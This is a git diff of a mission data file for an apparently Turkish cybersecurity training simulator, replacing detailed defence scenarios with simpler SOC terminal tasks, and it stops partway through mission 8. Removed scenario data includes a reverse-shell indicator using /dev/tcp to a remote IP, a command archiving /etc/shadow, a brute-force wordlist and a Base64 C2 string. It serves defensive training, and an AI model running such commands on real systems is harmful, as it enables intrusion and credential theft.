@@ -1,1348 +1,740 @@
-import type { Mission } from '../types/simulator';
+import type { SocMission } from '../types/simulator';
 
-export const MISSIONS: Mission[] = [
+export const SOC_MISSIONS: SocMission[] = [
   {
-    id: 1,
-    code: 'OP-01',
-    chapter: 1,
-    chapterTitle: 'Bölüm 1: Ağ Keşfi ve Çevre Savunması',
-    title: 'Şüpheli Port Taraması ve Telnet Kapatma',
-    role: 'Savunma (Blue Team)',
-    category: 'Ağ Güvenliği',
-    difficulty: 'Başlangıç',
-    xpReward: 150,
-    estimatedMinutes: 3,
-    briefing:
-      'Merkez ağ geçidine dış bir IP adresinden ardışık port taraması geliyor. Açık portları tara, kayıt dosyasından saldırgan IP adresini tespit et, zafiyetli Telnet portunu kapat ve saldırganı güvenlik duvarında engelle.',
-    targetHost: 'gw-istanbul-01.corp.local',
-    targetIp: '10.132.0.1',
-    attackerIp: '185.220.101.47',
-    threatLabel: 'SYN Port Taraması + Açık Telnet (23)',
-    ports: [
-      { port: 22, service: 'ssh', state: 'open', banner: 'OpenSSH 9.2p1 Debian' },
-      { port: 23, service: 'telnet', state: 'vulnerable', banner: 'Legacy Telnetd 0.17 (Şifresiz)' },
-      { port: 80, service: 'http', state: 'filtered', banner: 'nginx reverse proxy' },
-      { port: 443, service: 'https', state: 'open', banner: 'nginx TLS 1.3 (Üretim)' },
-    ],
-    processes: [
-      { pid: 1024, user: 'root', name: 'nginx', detail: 'Üretim HTTPS ters vekil sunucusu' },
-      { pid: 1410, user: 'root', name: 'sshd', detail: 'OpenSSH yönetim servisi' },
-      { pid: 2290, user: 'root', name: 'in.telnetd', suspicious: true, detail: 'Eski bakım Telnet servisi (Port 23)' },
-    ],
-    files: {
-      'auth.log':
-        '04:11:02 gw-01 sshd[1410]: Failed password for root from 185.220.101.47 port 52410\n04:11:04 gw-01 sshd[1410]: Failed password for admin from 185.220.101.47 port 52412\n04:11:09 gw-01 kernel: [UFW] SYN flood probe SRC=185.220.101.47 DPT=23\n04:11:12 gw-01 kernel: [UFW] Port sweep 1-1024 SRC=185.220.101.47',
-      'firewall.rules':
-        'ALLOW TCP 443 ANY\nALLOW TCP 22 10.132.0.0/16\nALLOW TCP 23 ANY   # ESKI BAKIM KURALI',
+    missionId: 'M01',
+    order: 1,
+    missionClass: 'TerminalBasicsMission',
+    missionName: 'SOC Terminaline Giriş',
+    description:
+      'Vardiya devir notunu okuyarak aktif operasyon doğrulama kodunu ekrana yazdır.',
+    objective:
+      'Mevcut dizini listele (ls) ve devir notu dosyasını okuyarak doğrulama kodunu görüntüle.',
+    hint: 'ls ile dosyaları listele, ardından cat welcome.txt komutunu çalıştır.',
+    difficulty: 1,
+    rewardXp: 100,
+    rewardScore: 100,
+    rewardItem: 'SOC Erişim Kartı',
+    scenarioData: {
+      startPath: ['home', 'analist'],
+      fileTree: {
+        '/': {
+          home: {
+            analist: {
+              'welcome.txt':
+                '=== CYBER SIMULATOR SOC MERKEZİ ===\nHoş geldin analist. Aktif vardiya başladı.\nOperasyon Doğrulama Kodu: SOC-2026\nSistem durumu normal. Sonraki görev için hazır ol.',
+              'notes.txt':
+                'Temel komutlar: ls, pwd, cd, cat, grep, scan, decode, block, help',
+            },
+          },
+          var: {
+            log: {
+              'boot.log': '[OK] SOC terminal oturumu başlatıldı.\n[OK] Ağ izleme aktif.',
+            },
+          },
+        },
+      },
+      solution: {},
     },
-    whoisInfo: '185.220.101.47 · ASN 205100 · Harici Tor Çıkış Düğümü · Risk: Yüksek',
-    objectives: [
-      {
-        id: 'm1_scan',
-        phase: 'Keşif',
-        label: 'Hedef ağ geçidindeki açık/zafiyetli portları tara',
-        hint: 'nmap 10.132.0.1 veya scan',
-        acceptedCommands: ['scan', 'nmap', 'nmap 10.132.0.1', 'nmap gw-istanbul-01.corp.local'],
-      },
-      {
-        id: 'm1_log',
-        phase: 'Analiz',
-        label: 'auth.log dosyasını okuyarak saldırgan IP adresini doğrula',
-        hint: 'cat auth.log',
-        acceptedCommands: ['cat auth.log', 'grep 185.220.101.47 auth.log', 'grep failed auth.log'],
-      },
-      {
-        id: 'm1_port',
-        phase: 'Müdahale',
-        label: 'Şifresiz Telnet (Port 23) servisini kapat',
-        hint: 'close-port 23',
-        acceptedCommands: ['close-port 23', 'ufw deny 23', 'kill 2290'],
-      },
-      {
-        id: 'm1_block',
-        phase: 'Müdahale',
-        label: 'Saldırgan IP adresini (185.220.101.47) güvenlik duvarında engelle',
-        hint: 'ufw deny 185.220.101.47 veya firewall block 185.220.101.47',
-        acceptedCommands: [
-          'ufw deny 185.220.101.47',
-          'firewall block 185.220.101.47',
-          'block 185.220.101.47',
-        ],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['close-port 443', 'ufw deny 443', 'kill 1024'],
-        damage: 20,
-        reason: 'Port 443 / nginx üretim HTTPS servisidir! Müşteri trafiği kesildi (-20% Bütünlük).',
-      },
-      {
-        matchPatterns: ['close-port 22', 'kill 1410'],
-        damage: 15,
-        reason: 'SSH yönetim erişimini kendi elinle kapattın (-15% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 2,
-    code: 'OP-02',
-    chapter: 1,
-    chapterTitle: 'Bölüm 1: Ağ Keşfi ve Çevre Savunması',
-    title: 'İnternete Açık Veritabanı Portu',
-    role: 'Savunma (Blue Team)',
-    category: 'Ağ Güvenliği',
-    difficulty: 'Başlangıç',
-    xpReward: 160,
-    estimatedMinutes: 3,
-    briefing:
-      'Finans PostgreSQL sunucusu yanlış güvenlik duvarı kuralı nedeniyle tüm dünyaya açık durumda. Kuralları ve aktif bağlantıları incele, yetkisiz harici IP adresini engelle ve PostgreSQL erişimini kilitle.',
-    targetHost: 'db-finance-02.corp.local',
-    targetIp: '10.132.4.20',
-    attackerIp: '91.134.208.19',
-    threatLabel: '0.0.0.0/0 Açık PostgreSQL (5432)',
-    ports: [
-      { port: 5432, service: 'postgresql', state: 'vulnerable', banner: 'PostgreSQL 16.2 (0.0.0.0/0)' },
-      { port: 22, service: 'ssh', state: 'filtered', banner: 'Yalnızca Bastion ağı' },
-    ],
-    processes: [
-      { pid: 3102, user: 'postgres', name: 'postgres', detail: 'Finans veritabanı servisi' },
-    ],
-    files: {
-      'firewall.rules':
-        'RULE 10: ALLOW TCP 5432 FROM 0.0.0.0/0   # KRITIK HATA\nRULE 20: ALLOW TCP 5432 FROM 10.132.2.0/24\nRULE 99: DENY ALL',
-      'connections.log':
-        '09:14:22 ESTAB 91.134.208.19:49102 -> 10.132.4.20:5432 user=postgres auth_fail\n09:14:25 ESTAB 10.132.2.15:51200 -> 10.132.4.20:5432 user=app_svc ok',
+    missionId: 'M02',
+    order: 2,
+    missionClass: 'HiddenConfigMission',
+    missionName: 'Gizli Yapılandırma Dosyası',
+    description:
+      'Sunucuda nokta (.) ile başlayan gizli bir yapılandırma dosyası içinde erişim anahtarı saklı.',
+    objective:
+      'Gizli dosyaları listele (-a) ve anahtar değerini (KEY_...) terminalde görüntüle.',
+    hint: 'ls -a ile gizli dosyayı gör, ardından cat .secret_config yaz.',
+    difficulty: 1,
+    rewardXp: 150,
+    rewardScore: 120,
+    rewardItem: 'Gizli Dosya Tarayıcısı',
+    scenarioData: {
+      startPath: ['etc', 'soc'],
+      fileTree: {
+        '/': {
+          etc: {
+            soc: {
+              'app.conf': 'service=soc-gateway\nport=8443\nmode=production',
+              '.secret_config':
+                '# Hassas Yapılandırma\nAPI_ENV=PROD\nACCESS_KEY=KEY_ALPHA_99\nROTATE=2026-12-31',
+            },
+          },
+        },
+      },
+      solution: {},
     },
-    whoisInfo: '91.134.208.19 · ASN 16276 · Harici VPS · Yetkisiz DB Bağlantı Denemesi',
-    objectives: [
-      {
-        id: 'm2_fw',
-        phase: 'Keşif',
-        label: 'firewall.rules dosyasını inceleyerek açık kuralı gör',
-        hint: 'cat firewall.rules',
-        acceptedCommands: ['cat firewall.rules', 'grep 5432 firewall.rules'],
-      },
-      {
-        id: 'm2_conn',
-        phase: 'Analiz',
-        label: 'connections.log dosyasından harici saldırgan IP adresini bul',
-        hint: 'cat connections.log',
-        acceptedCommands: ['cat connections.log', 'grep auth_fail connections.log', 'netstat'],
-      },
-      {
-        id: 'm2_block',
-        phase: 'Müdahale',
-        label: '91.134.208.19 IP adresini güvenlik duvarında engelle',
-        hint: 'ufw deny 91.134.208.19',
-        acceptedCommands: [
-          'ufw deny 91.134.208.19',
-          'firewall block 91.134.208.19',
-          'block 91.134.208.19',
-        ],
-      },
-      {
-        id: 'm2_patch',
-        phase: 'Müdahale',
-        label: 'Veritabanı erişim kuralını sadece iç ağa sınırla (patch firewall)',
-        hint: 'patch firewall',
-        acceptedCommands: ['patch firewall', 'patch 5432', 'patch postgresql'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 3102', 'ufw deny 10.132.2.15', 'firewall block 10.132.2.15'],
-        damage: 25,
-        reason: 'Uygulama sunucusunu veya veritabanı sürecini durdurdun! Finans sistemi çöktü (-25% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 3,
-    code: 'OP-03',
-    chapter: 1,
-    chapterTitle: 'Bölüm 1: Ağ Keşfi ve Çevre Savunması',
-    title: 'Yetkili Sızma Testi: Zayıf SSH Erişimi',
-    role: 'Sızma Testi (Red Team)',
-    category: 'Ağ Güvenliği',
-    difficulty: 'Başlangıç',
-    xpReward: 170,
-    estimatedMinutes: 4,
-    briefing:
-      'Kırmızı Takım Görevi: Test laboratuvarındaki `lab-edge-03` sunucusunun güvenliğini denetle. Açık servisleri tara, sızmış parola listesini incele, zayıf hesaba yetkili erişim testi (bruteforce) uygula ve ele geçirilen bayrağı (flag) doğrula.',
-    targetHost: 'lab-edge-03.test.local',
-    targetIp: '10.132.12.30',
-    attackerIp: '10.132.99.5',
-    threatLabel: 'Red Team Pentest · Zayıf Servis Hesabı',
-    ports: [
-      { port: 22, service: 'ssh', state: 'vulnerable', banner: 'OpenSSH 8.2 (Parola Girişi Açık)' },
-      { port: 8080, service: 'http-dev', state: 'open', banner: 'Dev Notes Portal' },
-    ],
-    processes: [
-      { pid: 882, user: 'root', name: 'sshd', detail: 'Parola doğrulaması aktif test SSH sunucusu' },
-    ],
-    files: {
-      'recon_notes.txt':
-        'Hedef geliştirme sunucusunda `staging_user` hesabının zayıf bir varsayılan parola kullandığı tahmin ediliyor.\nTest kuralı: Yalnızca `10.132.12.30` üzerinde yetkili parola testi yap.',
-      'wordlist.txt': 'admin123\nstaging2026\nqwerty132\npassword1',
+    missionId: 'M03',
+    order: 3,
+    missionClass: 'AuthLogAnalysisMission',
+    missionName: 'Kimlik Doğrulama Log Analizi',
+    description:
+      'SSH sunucusuna yapılan başarısız giriş denemeleri auth.log dosyasında birikti.',
+    objective:
+      'grep komutuyla auth.log dosyasını süzerek saldırganın IP adresini tespit et.',
+    hint: 'grep FAILED auth.log veya grep invalid auth.log komutunu çalıştır.',
+    difficulty: 1,
+    rewardXp: 200,
+    rewardScore: 140,
+    rewardItem: 'Log Süzme Modülü',
+    scenarioData: {
+      startPath: ['var', 'log'],
+      fileTree: {
+        '/': {
+          var: {
+            log: {
+              'auth.log': [
+                '2026-04-12 08:11:02 sshd[1201]: Accepted publickey for admin from 10.0.1.14 port 52411',
+                '2026-04-12 08:12:44 sshd[1208]: FAILED password for root from 185.220.101.45 port 44102',
+                '2026-04-12 08:12:47 sshd[1209]: FAILED password for root from 185.220.101.45 port 44108',
+                '2026-04-12 08:12:51 sshd[1210]: FAILED password for admin from 185.220.101.45 port 44119',
+                '2026-04-12 08:13:20 sshd[1215]: Accepted password for deploy from 10.0.2.21 port 49812',
+              ].join('\n'),
+              'syslog': 'kernel: eth0 link up 1000Mbps\ncron: backup job finished',
+            },
+          },
+        },
+      },
+      solution: {},
     },
-    whoisInfo: '10.132.12.30 · Yetkili Kırmızı Takım Test Sunucusu (Kapsam İçi)',
-    decryptedMessage: 'BAYRAK DOĞRULANDI -> FLAG{CS132_WEAK_SSH_AUDIT_OK}',
-    objectives: [
-      {
-        id: 'm3_scan',
-        phase: 'Keşif',
-        label: 'Hedef test sunucusunda port taraması yap',
-        hint: 'nmap 10.132.12.30',
-        acceptedCommands: ['scan', 'nmap', 'nmap 10.132.12.30'],
-      },
-      {
-        id: 'm3_notes',
-        phase: 'Analiz',
-        label: 'recon_notes.txt dosyasını okuyarak hedef kullanıcı adını belirle',
-        hint: 'cat recon_notes.txt',
-        acceptedCommands: ['cat recon_notes.txt', 'cat wordlist.txt'],
-      },
-      {
-        id: 'm3_brute',
-        phase: 'Sızma',
-        label: 'staging_user hesabı üzerinde yetkili SSH parola denetimi çalıştır',
-        hint: 'bruteforce staging_user',
-        acceptedCommands: [
-          'bruteforce staging_user',
-          'bruteforce 10.132.12.30',
-          'exploit ssh',
-          'exploit 10.132.12.30',
-        ],
-      },
-      {
-        id: 'm3_flag',
-        phase: 'Müdahale',
-        label: 'Zafiyeti raporlamak için elde edilen şifreli bayrağı çöz (decrypt)',
-        hint: 'decrypt',
-        acceptedCommands: ['decrypt', 'decrypt flag', 'patch ssh'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['bruteforce root', 'ufw deny 10.132.99.5'],
-        damage: 15,
-        reason: 'Kapsam dışı hesap denemesi IDS alarmını tetikledi (-15% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 4,
-    code: 'OP-04',
-    chapter: 1,
-    chapterTitle: 'Bölüm 1: Ağ Keşfi ve Çevre Savunması',
-    title: 'Sahte Kablosuz Erişim Noktası (Evil Twin)',
-    role: 'Savunma (Blue Team)',
-    category: 'Ağ Güvenliği',
-    difficulty: 'Başlangıç',
-    xpReward: 165,
-    estimatedMinutes: 4,
-    briefing:
-      'Kampüste kurumsal Wi-Fi adıyla birebir aynı ikinci bir açık erişim noktası yayın yapıyor. Kablosuz tarama ve DHCP kira kayıtlarını incele, sahte cihazı ağdan izole et.',
-    targetHost: 'wlan-ctrl-01.corp.local',
-    targetIp: '10.132.10.5',
-    attackerIp: '10.132.10.244',
-    threatLabel: 'Evil Twin · Şifresiz Sahte Wi-Fi',
-    ports: [
-      { port: 1812, service: 'radius', state: 'open', banner: 'FreeRADIUS 3.2 (802.1X)' },
-      { port: 8080, service: 'captive-portal', state: 'vulnerable', banner: 'Sahte Portal Aktif' },
-    ],
-    processes: [
-      { pid: 4011, user: 'radiusd', name: 'freeradius', detail: 'Kurumsal 802.1X doğrulama' },
-    ],
-    files: {
-      'wifi_scan.log':
-        'SSID=CORP-SECURE  BSSID=AA:BB:CC:11:22:01  ENC=WPA3-Enterprise  CH=36  SIGNAL=-48dBm\nSSID=CORP-SECURE  BSSID=DE:AD:BE:EF:99:13  ENC=OPEN (Captive)   CH=6   SIGNAL=-31dBm',
-      'dhcp.leases':
-        '10.132.10.244  DE:AD:BE:EF:99:13  hostname=rogue-ap-mini  port=SW-FLOOR2-P14',
+    missionId: 'M04',
+    order: 4,
+    missionClass: 'PortDiscoveryMission',
+    missionName: 'Açık Port Keşfi',
+    description:
+      'İç ağdaki 10.10.1.5 hedef sunucusunda şifrelenmemiş tehlikeli bir yönetim servisi açık olabilir.',
+    objective: 'scan komutuyla hedef IP adresini tarayıp açık Telnet portunu ortaya çıkar.',
+    hint: 'scan 10.10.1.5 komutunu çalıştır.',
+    difficulty: 2,
+    rewardXp: 200,
+    rewardScore: 150,
+    rewardItem: 'Nmap Keşif Kiti',
+    scenarioData: {
+      startPath: ['home', 'analist'],
+      fileTree: {
+        '/': {
+          home: {
+            analist: {
+              'targets.txt': 'Dahili Tarama Kapsamı:\n10.10.1.5 - Eski Uygulama Sunucusu\n10.10.1.12 - DB Node',
+            },
+          },
+        },
+      },
+      networkMap: {
+        '10.10.1.5':
+          'PORT     STATE  SERVICE\n22/tcp   open   ssh (OpenSSH 8.9)\n23/tcp   open   telnet (RİSKLİ - Şifresiz!)\n80/tcp   open   http (nginx 1.24)',
+        '10.10.1.12':
+          'PORT     STATE  SERVICE\n5432/tcp open   postgresql (İç ağ kısıtlı)',
+      },
+      solution: {},
     },
-    whoisInfo: '10.132.10.244 · Switch Portu: SW-FLOOR2-P14 · Yetkisiz Donanım MAC: DE:AD:BE:EF:99:13',
-    objectives: [
-      {
-        id: 'm4_wifi',
-        phase: 'Keşif',
-        label: 'wifi_scan.log dosyasını inceleyerek sahte BSSID tespit et',
-        hint: 'cat wifi_scan.log',
-        acceptedCommands: ['cat wifi_scan.log', 'grep open wifi_scan.log'],
-      },
-      {
-        id: 'm4_dhcp',
-        phase: 'Analiz',
-        label: 'dhcp.leases dosyasından sahte cihazın IP adresini bul',
-        hint: 'cat dhcp.leases',
-        acceptedCommands: ['cat dhcp.leases', 'grep rogue dhcp.leases'],
-      },
-      {
-        id: 'm4_isolate',
-        phase: 'Müdahale',
-        label: 'Sahte erişim noktasını (10.132.10.244) ağdan izole et',
-        hint: 'isolate 10.132.10.244',
-        acceptedCommands: ['isolate 10.132.10.244', 'ufw deny 10.132.10.244', 'block 10.132.10.244'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['isolate 10.132.10.5', 'kill 4011'],
-        damage: 25,
-        reason: 'Meşru RADIUS kontrolcüsünü devre dışı bıraktın! Tüm kampüs Wi-Fi kesildi (-25% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 5,
-    code: 'OP-05',
-    chapter: 1,
-    chapterTitle: 'Bölüm 1: Ağ Keşfi ve Çevre Savunması',
-    title: 'DNS Önbellek Zehirlenmesi',
-    role: 'Savunma (Blue Team)',
-    category: 'Ağ Güvenliği',
-    difficulty: 'Orta',
-    xpReward: 175,
-    estimatedMinutes: 4,
-    briefing:
-      'İç portal adresi sahte bir dış sunucuya yönleniyor. DNS önbelleğini incele, yönlendirme izini takip et, sahte hedefi engelle ve DNSSEC sertleştirmesini uygula.',
-    targetHost: 'dns-resolver-01.corp.local',
-    targetIp: '10.132.0.53',
-    attackerIp: '203.0.113.88',
-    threatLabel: 'DNS Cache Poisoning · DNSSEC Kapalı',
-    ports: [
-      { port: 53, service: 'dns', state: 'vulnerable', banner: 'BIND 9.16 (DNSSEC Devre Dışı)' },
-    ],
-    processes: [
-      { pid: 530, user: 'bind', name: 'named', detail: 'Kurumsal DNS çözümleyici' },
-    ],
-    files: {
-      'dns_cache.log':
-        'portal.corp.local   A   203.0.113.88   TTL=86400  (BEKLENEN: 10.132.1.10)\nmail.corp.local     A   10.132.1.25    TTL=3600',
-      'named.conf': 'recursion yes;\nallow-query { any; };\ndnssec-validation no;',
+    missionId: 'M05',
+    order: 5,
+    missionClass: 'ServiceAuditMission',
+    missionName: 'Zafiyetli Servis Denetimi',
+    description:
+      'Uygulama sunucusunun servis denetim raporunda kritik bir arka kapı zafiyeti işaretlendi.',
+    objective:
+      'services klasöründeki raporu veya ağ taramasını inceleyerek CVE arka kapı kodunu bul.',
+    hint: 'cd services && cat audit.log veya find audit yazarak dosyayı bul ve cat ile oku.',
+    difficulty: 2,
+    rewardXp: 250,
+    rewardScore: 160,
+    rewardItem: 'CVE Denetim Defteri',
+    scenarioData: {
+      startPath: ['opt'],
+      fileTree: {
+        '/': {
+          opt: {
+            services: {
+              'inventory.txt': 'vsftpd 2.3.4\nnginx 1.24.0\nopenssh 9.1p1',
+              'audit.log':
+                '[HIGH] 10.10.2.8:21 vsftpd 2.3.4 — BACKDOOR_CVE_2011 tespit edildi!\n[LOW] nginx server header gizlenmeli.',
+            },
+          },
+        },
+      },
+      networkMap: {
+        '10.10.2.8':
+          'PORT    STATE  SERVICE\n21/tcp  open   vsftpd 2.3.4 (BACKDOOR_CVE_2011)\n443/tcp open   https',
+      },
+      solution: {},
     },
-    whoisInfo: '203.0.113.88 · Kayıtsız Harici Sunucu · Sahte Giriş Portalı',
-    objectives: [
-      {
-        id: 'm5_cat',
-        phase: 'Keşif',
-        label: 'dns_cache.log dosyasındaki zehirlenmiş kaydı incele',
-        hint: 'cat dns_cache.log',
-        acceptedCommands: ['cat dns_cache.log', 'grep portal dns_cache.log'],
-      },
-      {
-        id: 'm5_trace',
-        phase: 'Analiz',
-        label: '203.0.113.88 yönlendirme izini doğrula',
-        hint: 'trace 203.0.113.88',
-        acceptedCommands: ['trace 203.0.113.88', 'whois 203.0.113.88'],
-      },
-      {
-        id: 'm5_block',
-        phase: 'Müdahale',
-        label: 'Sahte portal IP adresini (203.0.113.88) engelle',
-        hint: 'ufw deny 203.0.113.88',
-        acceptedCommands: ['ufw deny 203.0.113.88', 'firewall block 203.0.113.88', 'block 203.0.113.88'],
-      },
-      {
-        id: 'm5_patch',
-        phase: 'Müdahale',
-        label: 'DNS önbelleğini temizle ve DNSSEC yamasını etkinleştir',
-        hint: 'patch dnssec',
-        acceptedCommands: ['patch dnssec', 'patch dns', 'patch named'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['close-port 53', 'kill 530'],
-        damage: 25,
-        reason: 'Kurumsal DNS servisini tamamen kapattın! Hiçbir alan adı çözülmüyor (-25% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 6,
-    code: 'OP-06',
-    chapter: 2,
-    chapterTitle: 'Bölüm 2: Kayıt Analizi ve Sızma Tespiti',
-    title: 'Gece Yarısı SSH İhlali',
-    role: 'Savunma (Blue Team)',
-    category: 'Kayıt Analizi',
-    difficulty: 'Başlangıç',
-    xpReward: 175,
-    estimatedMinutes: 4,
-    briefing:
-      'Yedekleme sunucusunda yüzlerce başarısız SSH girişinin ardından tek bir başarılı oturum açıldı. Kayıtlarda başarılı girişi filtrele, ele geçirilen hesabın yetkisini iptal et ve saldırgan IP adresini engelle.',
-    targetHost: 'backup-01.corp.local',
-    targetIp: '10.132.8.10',
-    attackerIp: '45.155.205.93',
-    threatLabel: 'SSH Brute Force Başarılı · /etc/shadow Riski',
-    ports: [{ port: 22, service: 'ssh', state: 'open', banner: 'OpenSSH 8.9' }],
-    processes: [
-      { pid: 7420, user: 'svc_backup', name: 'tar', suspicious: true, detail: 'tar -czf /tmp/.dump.tar.gz /etc/shadow' },
-    ],
-    files: {
-      'auth.log':
-        '03:02:11 Failed password for deploy from 45.155.205.93\n03:02:12 Failed password for deploy from 45.155.205.93\n03:04:41 Accepted password for svc_backup from 45.155.205.93 port 54012\n03:05:19 sudo: svc_backup : COMMAND=/bin/tar -czf /tmp/.dump.tar.gz /etc/shadow',
+    missionId: 'M06',
+    order: 6,
+    missionClass: 'PayloadDecodeMission',
+    missionName: 'Base64 Yük Çözümleme',
+    description:
+      'İzlenen şüpheli HTTP isteğinden Base64 ile kodlanmış bir komut yükü ele geçirildi.',
+    objective:
+      'decode komutuyla payload.b64 dosyasındaki gizli veriyi çöz ve C2 yönlendirme dizgesini çıkar.',
+    hint: 'cat payload.b64 | decode komutunu kullanabilirsin.',
+    difficulty: 2,
+    rewardXp: 250,
+    rewardScore: 170,
+    rewardItem: 'Yük Çözümleyici',
+    scenarioData: {
+      startPath: ['tmp', 'capture'],
+      fileTree: {
+        '/': {
+          tmp: {
+            capture: {
+              'payload.b64': 'QzJfSU5ESVJfMTAuMC4wLjk=',
+              'capture_note.txt': 'Kaynak: şüpheli beacon başlığı. Format: Base64',
+            },
+          },
+        },
+      },
+      solution: {},
     },
-    whoisInfo: '45.155.205.93 · ASN 49505 · Botnet SSH Tarama Düğümü',
-    objectives: [
-      {
-        id: 'm6_grep',
-        phase: 'Keşif',
-        label: 'auth.log içinde Accepted kelimesini arayarak ele geçirilen hesabı bul',
-        hint: 'grep Accepted auth.log',
-        acceptedCommands: ['grep accepted auth.log', 'cat auth.log'],
-      },
-      {
-        id: 'm6_kill',
-        phase: 'Müdahale',
-        label: 'Gölge dosyayı arşivleyen zararlı süreci (ps ile PID bul) sonlandır',
-        hint: 'Önce ps yaz, sonra kill 7420',
-        acceptedCommands: ['kill 7420'],
-      },
-      {
-        id: 'm6_revoke',
-        phase: 'Müdahale',
-        label: 'Ele geçirilen svc_backup hesabının oturumunu ve erişimini iptal et',
-        hint: 'revoke svc_backup',
-        acceptedCommands: ['revoke svc_backup'],
-      },
-      {
-        id: 'm6_block',
-        phase: 'Müdahale',
-        label: 'Saldırgan IP adresini (45.155.205.93) engelle',
-        hint: 'ufw deny 45.155.205.93',
-        acceptedCommands: ['ufw deny 45.155.205.93', 'firewall block 45.155.205.93', 'block 45.155.205.93'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['revoke deploy'],
-        damage: 15,
-        reason: 'deploy hesabı ele geçirilmedi; üretim dağıtım hesabını gereksiz yere kilitledin (-15% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 7,
-    code: 'OP-07',
-    chapter: 2,
-    chapterTitle: 'Bölüm 2: Kayıt Analizi ve Sızma Tespiti',
-    title: 'Oltalama (Phishing) Kampanyası Müdahalesi',
-    role: 'Savunma (Blue Team)',
-    category: 'Kayıt Analizi',
-    difficulty: 'Başlangıç',
-    xpReward: 180,
-    estimatedMinutes: 4,
-    briefing:
-      'İnsan kaynakları adına gönderilmiş sahte bordro e-postası gelen kutularına düştü. E-posta başlığını ve tıklama kayıtlarını incele, sahte alan adını sinkhole et ve gönderici IP adresini engelle.',
-    targetHost: 'mail-gw-01.corp.local',
-    targetIp: '10.132.1.25',
-    attackerIp: '198.51.100.64',
-    threatLabel: 'SPF/DMARC Fail · Kimlik Avı Bağlantısı',
-    ports: [{ port: 25, service: 'smtp', state: 'open', banner: 'Postfix ESMTP' }],
-    processes: [
-      { pid: 912, user: 'postfix', name: 'master', detail: 'Kurumsal e-posta geçiş servisi' },
-    ],
-    files: {
-      'mail.eml':
-        'From: "IK Bordro" <ik@corp-local.com>\nReply-To: verify@bordro-guncelle-tr.xyz\nReturn-Path: <bounce@198-51-100-64.evilhost.net>\nAuthentication-Results: spf=fail; dkim=none; dmarc=fail\nLink: https://bordro-guncelle-tr.xyz/login',
-      'click_audit.log': 'TIKLAYAN KULLANICILAR: ayse.k (oturum riskli)',
+    missionId: 'M07',
+    order: 7,
+    missionClass: 'BruteForceBlockMission',
+    missionName: 'Brute-Force Saldırısını Engelleme',
+    description:
+      'Dış bir IP adresi saniyede onlarca kez yönetici hesabına parola denemesi yapıyor.',
+    objective:
+      'ssh_alerts.log dosyasını inceleyip saldırgan IP adresini block komutuyla güvenlik duvarında engelle.',
+    hint: 'cat ssh_alerts.log ile saldırgan IP adresini bul, sonra block 45.33.22.11 çalıştır.',
+    difficulty: 2,
+    rewardXp: 300,
+    rewardScore: 180,
+    rewardItem: 'Firewall Kural Seti',
+    scenarioData: {
+      startPath: ['var', 'log'],
+      fileTree: {
+        '/': {
+          var: {
+            log: {
+              'ssh_alerts.log': [
+                '[ALERT] 09:01:12 45.33.22.11 -> 10.0.0.5 (142 failed SSH attempts)',
+                '[ALERT] 09:01:19 45.33.22.11 -> 10.0.0.5 (219 failed SSH attempts)',
+                '[INFO]  09:01:25 10.0.0.14 -> 10.0.0.5 (authorized monitoring check)',
+              ].join('\n'),
+            },
+          },
+        },
+      },
+      whois: {
+        '45.33.22.11': 'AS63949 — Anonim VPN Çıkış Düğümü (Brute-Force Kaynağı)',
+      },
+      solution: {
+        blocked: ['45.33.22.11'],
+      },
     },
-    whoisInfo: 'bordro-guncelle-tr.xyz · 2 gün önce kaydedildi · Yüksek Kimlik Avı Riski',
-    objectives: [
-      {
-        id: 'm7_mail',
-        phase: 'Keşif',
-        label: 'mail.eml başlıklarını okuyarak SPF/DMARC durumunu ve sahte alan adını bul',
-        hint: 'cat mail.eml',
-        acceptedCommands: ['cat mail.eml'],
-      },
-      {
-        id: 'm7_sinkhole',
-        phase: 'Müdahale',
-        label: 'Sahte alan adını (bordro-guncelle-tr.xyz) DNS sinkhole listesine al',
-        hint: 'sinkhole bordro-guncelle-tr.xyz',
-        acceptedCommands: ['sinkhole bordro-guncelle-tr.xyz', 'block bordro-guncelle-tr.xyz'],
-      },
-      {
-        id: 'm7_block',
-        phase: 'Müdahale',
-        label: 'Gönderici IP adresini (198.51.100.64) engelle',
-        hint: 'ufw deny 198.51.100.64',
-        acceptedCommands: ['ufw deny 198.51.100.64', 'firewall block 198.51.100.64', 'block 198.51.100.64'],
-      },
-      {
-        id: 'm7_revoke',
-        phase: 'Müdahale',
-        label: 'Bağlantıya tıklayan ayse.k hesabının oturumunu sıfırla',
-        hint: 'revoke ayse.k',
-        acceptedCommands: ['revoke ayse.k'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 912', 'close-port 25'],
-        damage: 20,
-        reason: 'Kurumsal SMTP e-posta sunucusunu tamamen kapattın (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 8,
-    code: 'OP-08',
-    chapter: 2,
-    chapterTitle: 'Bölüm 2: Kayıt Analizi ve Sızma Tespiti',
-    title: 'Ters Kabuk (Reverse Shell) ve Cron Kalıcılığı',
-    role: 'Savunma (Blue Team)',
-    category: 'Kayıt Analizi',
-    difficulty: 'Orta',
-    xpReward: 190,
-    estimatedMinutes: 5,
-    briefing:
-      'Web sunucusu her 5 dakikada bir dış C2 sunucusuna ters kabuk açıyor. Çalışan süreçleri ve crontab dosyasını incele, aktif kabuk sürecini öldür, C2 IP adresini blokla ve zararlı cron görevini yamala.',
-    targetHost: 'web-prod-03.corp.local',
-    targetIp: '10.132.3.13',
-    attackerIp: '194.26.135.211',
-    threatLabel: 'Aktif Reverse Shell (Port 4444) + Cron Persistence',
-    ports: [
-      { port: 443, service: 'https', state: 'open', banner: 'Apache 2.4.58' },
-      { port: 4444, service: 'c2-outbound', state: 'vulnerable', banner: 'Ters Kabuk Çıkışı Aktif' },
-    ],
-    processes: [
-      { pid: 1120, user: 'www-data', name: 'apache2', detail: 'Üretim web sunucusu' },
-      { pid: 9912, user: 'root', name: 'bash -i', suspicious: true, detail: '/dev/tcp/194.26.135.211/4444' },
